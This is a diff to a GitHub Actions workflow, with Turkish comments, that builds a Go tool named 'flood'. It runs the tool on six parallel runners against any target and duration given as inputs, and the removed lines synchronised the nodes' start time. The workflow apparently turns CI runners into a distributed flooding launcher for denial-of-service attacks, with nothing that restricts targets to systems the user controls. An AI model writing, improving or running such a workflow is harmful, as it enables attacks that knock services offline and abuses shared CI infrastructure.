@@ -20,35 +20,33 @@ jobs:
     strategy:
       fail-fast: false
       matrix:
-        id: [1, 2, 3, 4, 5, 6]   # <-- 6 node
+        id: [1, 2, 3, 4, 5, 6]
     steps:
       - uses: actions/checkout@v4
 
       - uses: actions/setup-go@v5
         with:
           go-version: "1.22"
+          cache-dependency-path: flood/go.sum
+
+      - name: Flood klasörü var mı?
+        run: |
+          test -f flood/go.mod || { echo "HATA: flood/go.mod yok"; ls -la; exit 1; }
 
       - name: Build
-        run: cd flood && go build -o flood .
-
-      - name: Sync start time
-        id: sync
-        run: |
-          # Tüm job'lar aynı epoch'a başlasın (10 sn sonrası)
-          START=$(($(date +%s) + 10))
-          echo "start=$START" >> "$GITHUB_OUTPUT"
-          echo "node ${{ matrix.id }} başlangıç: $START"
+        working-directory: flood
+        run: go build -o flood .
 
       - name: Flood
+        working-directory: flood
         run: |
-          cd flood
-          WAIT=$(( ${{ steps.sync.outputs.start }} - $(date +%s) ))
-          [ "$WAIT" -gt 0 ] && sleep "$WAIT"
           ./flood -target "${{ inputs.target }}" -dur "${{ inputs.duration }}s" \
                   -workers 8 -size 64 | tee result-${{ matrix.id }}.txt
 
       - name: Upload result
+        if: always()
         uses: actions/upload-artifact@v4
         with:
           name: result-node-${{ matrix.id }}
           path: flood/result-${{ matrix.id }}.txt
+          if-no-files-found: warn
